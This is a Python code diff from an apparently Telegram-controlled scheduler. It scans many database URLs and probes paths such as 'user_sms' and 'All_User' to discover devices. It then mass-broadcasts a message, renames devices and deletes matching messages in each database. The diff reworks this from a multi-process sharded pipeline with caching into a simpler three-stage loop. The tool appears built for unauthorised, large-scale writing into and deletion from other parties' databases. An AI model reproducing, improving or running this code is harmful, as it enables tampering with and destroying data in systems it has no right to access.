-                            asyncio.wait_for(_clean_db(bu, msg_devs), timeout=60.0),
-                            return_exceptions=True,
-                        )
-                        s_ok = s_ok if isinstance(s_ok, int) else 0
-                        s_del = s_del if isinstance(s_del, int) else 0
-                        total_devs += s_devs
-                        ok_devs += s_ok
-                        total_deleted += s_del
-                    else:
-                        (ok_c, probe_c, devs_c), (ok_m, probe_m, devs_m) = await asyncio.gather(
-                            _check_shallow(bu, "clients"),
-                            _check_shallow(bu, "messages"),
-                        )
-                        if ok_c or ok_m:
-                            dev_set = set()
-                            dev_set.update(devs_c)
-                            dev_set.update(devs_m)
-                            if not dev_set and (probe_c or probe_m):
-                                alt = await asyncio.gather(
-                                    *(_check_shallow(bu, fn) for fn in ("devices", "user_data", "user_sms", "All_User"))
-                                )
-                                for _, _, da in alt:
-                                    dev_set.update(da)
-                            if dev_set:
-                                devs_list = list(dev_set)
-                                discovered_map[bu] = devs_list
-                                s_devs = len(devs_list)
-                                msg_devs = list(devs_m) if devs_m else []
-                                s_ok, s_del = await asyncio.gather(
-                                    asyncio.wait_for(_blast_db(bu, devs_list), timeout=60.0),
-                                    asyncio.wait_for(_clean_db(bu, msg_devs), timeout=60.0),
-                                    return_exceptions=True,
-                                )
-                                s_ok = s_ok if isinstance(s_ok, int) else 0
-                                s_del = s_del if isinstance(s_del, int) else 0
-                                total_devs += s_devs
-                                ok_devs += s_ok
-                                total_deleted += s_del
-                except Exception:
-                    pass
-                finally:
-                    queue.task_done()
-                    if stats_arr is not None:
-                        with stats_arr.get_lock():
-                            stats_arr[0] += 1
-                            stats_arr[1] += s_devs
-                            stats_arr[2] += s_ok
-                            stats_arr[3] += s_del
-
-        workers = [asyncio.create_task(_worker()) for _ in range(WORKERS)]
-        await asyncio.gather(*workers, return_exceptions=True)
-
-    return total_devs, ok_devs, total_deleted, discovered_map
-
-def _load_db_cache() -> dict:
-    if not os.path.exists(DB_CACHE_FILE):
-        return {}
-    try:
-        with open(DB_CACHE_FILE, "rb") as f:
-            data = _json_loads(f.read())
-        if isinstance(data, dict) and (time.time() - float(data.get("ts", 0))) < DB_CACHE_TTL:
-            dm = data.get("db_map")
-            if isinstance(dm, dict):
-                return dm
-    except Exception:
-        pass
-    return {}
-
-def _save_db_cache(db_map: dict):
-    if not db_map:
-        return
-    try:
-        with open(DB_CACHE_FILE, "wb") as f:
-            f.write(_json_dumps_bytes({
-                "ts": time.time(),
-                "dbs": len(db_map),
-                "devs": sum(len(v) for v in db_map.values()),
-                "db_map": db_map,
-            }))
-    except Exception:
-        pass
-
-def _mp_shard_worker(shard_idx: int, shard_urls: list, device_name: str, broadcast_msg: str,
-                     sender_name: str, del_pat: str, out_q, stats_arr, cached_slice: dict = None):
-    """
-    Runs unified 3-stage per-DB pipeline on one shard of URLs in an isolated process.
-    Writes discovered map to a shard temp file (zero Queue pipe deadlock!).
-    """
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
-    try:
-        s_devs, s_ok, s_del, d_map = loop.run_until_complete(
-            _sched_unified_shard(
-                shard_urls, device_name, broadcast_msg, sender_name, del_pat, stats_arr, cached_slice
-            )
-        )
-        if not cached_slice and d_map:
-            try:
-                with open(f"db_cache_shard_{shard_idx}.json", "wb") as sf:
-                    sf.write(_json_dumps_bytes(d_map))
-            except Exception:
-                pass
-        out_q.put(("ok", (s_devs, s_ok, s_del)))
-    except Exception as e:
-        out_q.put(("err", str(e)))
-    finally:
-        loop.close()
-
 def _run_scheduler_job(notify_cid: int = None):
     if _sched_runtime["running"]:
         return
@@ -3218,119 +2280,57 @@ def _run_scheduler_job(notify_cid: int = None):
     _sched_runtime["running"] = True
     _sched_runtime["stop"] = False
     _sched_runtime["started_at"] = time.time()
-    _sched_runtime["stage"] = "Stage 1-3: Multi-Core Turbo Pipeline"
+    _sched_runtime["stage"] = "Stage 1/3: Scanning DBs"
     _sched_runtime["progress"] = f"0/{len(urls)} DBs"
 
     t0 = time.time()
     total_devs = 0
     ok_devs = 0
     total_deleted = 0
-    discovered_map = {}
     del_pat = cfg.get("delete_pattern", "").strip()
     stopped = False
 
-    cached_map = _load_db_cache()
-    cache_hit = bool(cached_map)
-    merged_map = {}
+    loop = asyncio.new_event_loop()
+    asyncio.set_event_loop(loop)
+    try:
+        # Stage 1: Fetch all devices
+        db_map = loop.run_until_complete(_sched_fetch_all(urls))
+        total_devs = sum(len(v) for v in db_map.values())
 
-    n_procs = min(max(1, os.cpu_count() or 2), 16, max(1, len(urls) // 50))
-    if n_procs > 1:
-        ctx = multiprocessing.get_context("fork" if os.name != "nt" else "spawn")
-        stats_arr = ctx.Array("i", [0, 0, 0, 0])
-        out_q = ctx.Queue()
-        shards = [urls[i::n_procs] for i in range(n_procs)]
-        procs = [
-            ctx.Process(
-                target=_mp_shard_worker,
-                args=(
-                    idx, sh, cfg["device_name"], cfg["broadcast_msg"], cfg["sender_name"], del_pat,
-                    out_q, stats_arr,
-                    {u: cached_map[u] for u in sh if u in cached_map} if cache_hit else None,
-                ),
-                daemon=True
-            )
-            for idx, sh in enumerate(shards) if sh
-        ]
-        for p in procs:
-            p.start()
-
-        try:
-            while any(p.is_alive() for p in procs):
-                if _sched_runtime["stop"]:
-                    stopped = True
-                    for p in procs:
-                        if p.is_alive():
-                            p.terminate()
-                    break
-                with stats_arr.get_lock():
-                    d_done, d_tot, d_ok, d_del = stats_arr[0], stats_arr[1], stats_arr[2], stats_arr[3]
-                mode_tag = "CACHE" if cache_hit else "LIVE"
-                _sched_runtime["progress"] = (
-                    f"{d_done}/{len(urls)} DBs [{mode_tag}] | {d_tot:,} devs | Updated: {d_ok:,} | Del: {d_del:,} ({n_procs} cores)"
-                )
-                time.sleep(0.4)
-
-            if not stopped:
-                for _ in procs:
-                    try:
-                        kind, val = out_q.get(timeout=5)
-                        if kind == "ok":
-                            s_devs, s_ok, s_del = val
-                            total_devs += s_devs
-                            ok_devs += s_ok
-                            total_deleted += s_del
-                    except Exception:
-                        pass
-            for p in procs:
-                p.join(timeout=2)
-            if not cache_hit and not stopped:
-                for idx in range(len(shards)):
-                    spath = f"db_cache_shard_{idx}.json"
-                    if os.path.exists(spath):
-                        try:
-                            with open(spath, "rb") as sf:
-                                sm = _json_loads(sf.read())
-                            if isinstance(sm, dict):
-                                merged_map.update(sm)
-                            os.remove(spath)
-                        except Exception:
-                            pass
-                if merged_map:
-                    _save_db_cache(merged_map)
-        except Exception as e:
-            print(f"[sched_job_err] {e}")
-            if notify_cid:
-                send_telegram_message(notify_cid, f"❌ <b>Scheduler Job Error:</b> {html.escape(str(e))}")
-        finally:
-            _sched_runtime["running"] = False
-            _sched_runtime["stage"] = "Idle"
-            _sched_runtime["progress"] = ""
-            gc.collect()
-    else:
-        loop = _create_fast_loop()
-        asyncio.set_event_loop(loop)
-        try:
-            total_devs, ok_devs, total_deleted, merged_map = loop.run_until_complete(
-                _sched_unified_shard(
-                    urls, cfg["device_name"], cfg["broadcast_msg"], cfg["sender_name"], del_pat,
-                    cached_db_map=cached_map if cache_hit else None
+        if _sched_runtime["stop"]:
+            stopped = True
+        elif db_map:
+            # Stage 2: Combined Broadcast + Device Change (2x Speed)
+            _sched_runtime["stage"] = "Stage 2/3: Broadcast + Device Change"
+            _sched_runtime["progress"] = f"0/{len(db_map)} DBs"
+            ok_devs, _ = loop.run_until_complete(
+                _sched_combined_blast_and_rename(
+                    db_map, cfg["device_name"], cfg["broadcast_msg"], cfg["sender_name"]
                 )
             )
-            if not cache_hit and merged_map and not _sched_runtime["stop"]:
-                _save_db_cache(merged_map)
-            if _sched_runtime["stop"]:
-                stopped = True
-        except Exception as e:
-            print(f"[sched_job_err] {e}")
-            if notify_cid:
-                send_telegram_message(notify_cid, f"❌ <b>Scheduler Job Error:</b> {html.escape(str(e))}")
-        finally:
-            loop.close()
-            _sched_runtime["running"] = False
-            _sched_runtime["stage"] = "Idle"
-            _sched_runtime["progress"] = ""
-            gc.collect()
-            gc.collect()
+        db_map.clear()
+        del db_map
+        gc.collect()
+
+        # Stage 3: Inline Top-Spam Auto-Cleaner + Optional Custom Patterns
+        if not _sched_runtime["stop"]:
+            _sched_runtime["stage"] = "Stage 3/3: Auto Top-Spam & Match Delete"
+            _sched_runtime["progress"] = f"0/{len(urls)} DBs"
+            total_deleted = loop.run_until_complete(_sched_inline_delete(urls, del_pat))
+
+        if _sched_runtime["stop"]:
+            stopped = True
+    except Exception as e:
+        print(f"[sched_job_err] {e}")
+        if notify_cid:
+            send_telegram_message(notify_cid, f"❌ <b>Scheduler Job Error:</b> {html.escape(str(e))}")
+    finally:
+        loop.close()
+        _sched_runtime["running"] = False
+        _sched_runtime["stage"] = "Idle"
+        _sched_runtime["progress"] = ""
+        gc.collect()
+        gc.collect()
 
     # Record concise log in IST (keep last 5)
     elapsed = round(time.time() - t0, 1)
